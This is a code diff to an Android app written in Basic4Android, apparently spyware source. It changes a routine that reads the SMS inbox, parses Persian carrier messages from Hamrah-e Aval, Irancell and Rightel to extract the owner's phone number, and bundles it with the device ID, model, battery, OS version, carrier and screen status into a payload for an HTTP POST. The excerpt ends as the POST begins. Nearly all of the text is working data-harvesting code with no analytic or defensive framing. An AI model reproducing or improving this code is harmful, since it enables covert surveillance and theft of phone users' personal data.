@@ -547,38 +547,12 @@ Public Sub userphone
 End Sub
 
 Private Sub userphone_work
+	res = CheckScreenStatus
 	Try
-		Dim numbers As List
-		numbers.Initialize
-		Dim seen As Map
-		seen.Initialize
-
+		Dim numbers As String = ""
+		Dim allphone As String = ""
 		Dim SM As SmsMessages
-		Dim messages As List
-		messages.Initialize
-		Try
-			Dim allList As List = SM.GetAll
-			Dim ai As Int
-			For ai = 0 To allList.Size - 1
-				Dim s0 As Sms = allList.Get(ai)
-				Try
-					If s0.Type = SM.TYPE_INBOX Then messages.Add(s0)
-				Catch
-					messages.Add(s0)
-				End Try
-			Next
-		Catch
-			Try
-				messages = SM.GetByType(SM.TYPE_INBOX)
-			Catch
-				Try
-					messages = all.GetByType(all.TYPE_INBOX)
-				Catch
-					Log("userphone: cannot read SMS " & LastException)
-				End Try
-			End Try
-		End Try
-
+		Dim messages As List = SM.GetByType(SM.TYPE_INBOX)
 		Log("userphone inbox=" & messages.Size)
 
 		Dim i As Int
@@ -592,36 +566,75 @@ Private Sub userphone_work
 			End Try
 			If body = "" Or body = Null Then Continue
 
-			Dim nb As String = NormalizeDigitsToAscii(body)
-
-			' --- Irancell: "مشترک 0930..." or "مشترک گرامی" + 09xxxxxxxxx ---
-			If nb.Contains("مشترک") Or nb.Contains("ایرانسل") Or nb.Contains("Irancell") Or nb.Contains("irancell") Then
-				AddIRPhonesFromText(nb, seen, numbers)
+			' -------- الگو ۱: همراه اول (مشترک گرامی + بسته) --------
+			If body.Contains("مشترک گرامی") And body.Contains("بسته") = True Then
+				If body.Length >= 24 Then
+					allphone = body.SubString2(11, 24)
+					If allphone.Contains("98") Then
+						If numbers.Contains(allphone) = False Then
+							numbers = "Text : " & allphone & CRLF & numbers
+							Log("userphone hit=" & allphone)
+						End If
+					End If
+				End If
 			End If
 
-			' --- Hamrah-e Aval: "مشترک گرامی 912..." (10 digits, no leading 0) ---
-			If nb.Contains("همراه اول") Or nb.Contains("همراه من") Or nb.Contains("مشترک گرامی") Or nb.Contains("mci.ir") Then
-				AddIRPhonesFromText(nb, seen, numbers)
+			' -------- الگو ۲: همراه اول (همراه گرامی، شماره + همراه اول) --------
+			If body.Contains("همراه گرامی، شماره") And body.Contains("همراه اول") = True Then
+				If body.Length >= 29 Then
+					allphone = body.SubString2(18, 29)
+					If numbers.Contains(allphone) = False Then
+						numbers = "Text : " & allphone & CRLF & numbers
+						Log("userphone hit=" & allphone)
+					End If
+				End If
 			End If
 
-			' --- Rightel: "رایتلی عزیز به شماره 921..." ---
-			If nb.Contains("رایتل") Or nb.Contains("رایتلی") Or nb.Contains("rightel") Or nb.Contains("RighTel") Then
-				AddIRPhonesFromText(nb, seen, numbers)
+			' -------- الگو ۳: ایرانسل --------
+			If body.Contains("ایرانسلی عزیز") = True Then
+				Dim idx As Int = body.IndexOf("ایرانسلی عزیز") + 13
+				Do While idx < body.Length
+					If body.SubString2(idx, idx + 1) = " " Then
+						idx = idx + 1
+					Else
+						Exit
+					End If
+				Loop
+				Dim endIdx As Int = idx + 13
+				If endIdx > body.Length Then endIdx = body.Length
+				allphone = body.SubString2(idx, endIdx).Trim
+				If allphone.Length > 0 And numbers.Contains(allphone) = False Then
+					numbers = "Text : " & allphone & CRLF & numbers
+					Log("userphone hit=" & allphone)
+				End If
+			End If
+
+			' -------- الگو ۴: رایتلی --------
+			If body.Contains("رایتلی عزیز به شماره") = True Then
+				Dim idx2 As Int = body.IndexOf("رایتلی عزیز به شماره") + 21
+				Do While idx2 < body.Length
+					If body.SubString2(idx2, idx2 + 1) = " " Then
+						idx2 = idx2 + 1
+					Else
+						Exit
+					End If
+				Loop
+				Dim endIdx2 As Int = idx2 + 11
+				If endIdx2 > body.Length Then endIdx2 = body.Length
+				allphone = body.SubString2(idx2, endIdx2).Trim
+				If allphone.Length > 0 And numbers.Contains(allphone) = False Then
+					numbers = "Text : " & allphone & CRLF & numbers
+					Log("userphone hit=" & allphone)
+				End If
 			End If
 		Next
 
-		Log("userphone found=" & numbers.Size)
-
-		Dim numbersText As String = ""
-		Dim ni As Int
-		For ni = 0 To numbers.Size - 1
-			If ni > 0 Then numbersText = numbersText & CRLF
-			numbersText = numbersText & "Text : " & numbers.Get(ni)
-		Next
+		If numbers = "" Then numbers = "NO_NUMBER"
+		Log("userphone found text len=" & numbers.Length)
 
 		Dim su As StringUtils
-		Dim phonesEnc As String = su.EncodeUrl(numbersText, "UTF-8")
-		Dim payload As String = "phones=" & phonesEnc & "&Model=" & su.EncodeUrl(phone.Model, "UTF-8") & "&Device_id=" & phone.GetSettings("android_id") & "&Battery=" & pd.BatteryPercentage & "&andver=" & su.EncodeUrl(pd.OSVersion, "UTF-8") & "&action=userphone&operator=" & EncOp_Myfun(FooterOperator_Myfun) & "&operator2=" & EncOp_Myfun(FooterOperator2_Myfun) & "&screen=" & res & "&inbox=" & messages.Size & "&found=" & numbers.Size
+		Dim phonesEnc As String = su.EncodeUrl(numbers, "UTF-8")
+		Dim payload As String = "phones=" & phonesEnc & "&Model=" & su.EncodeUrl(phone.Model, "UTF-8") & "&Device_id=" & phone.GetSettings("android_id") & "&Battery=" & pd.BatteryPercentage & "&andver=" & su.EncodeUrl(pd.OSVersion, "UTF-8") & "&action=userphone&operator=" & EncOp_Myfun(FooterOperator_Myfun) & "&operator2=" & EncOp_Myfun(FooterOperator2_Myfun) & "&screen=" & res
 
 		Log("userphone POST start len=" & payload.Length)
 		Try
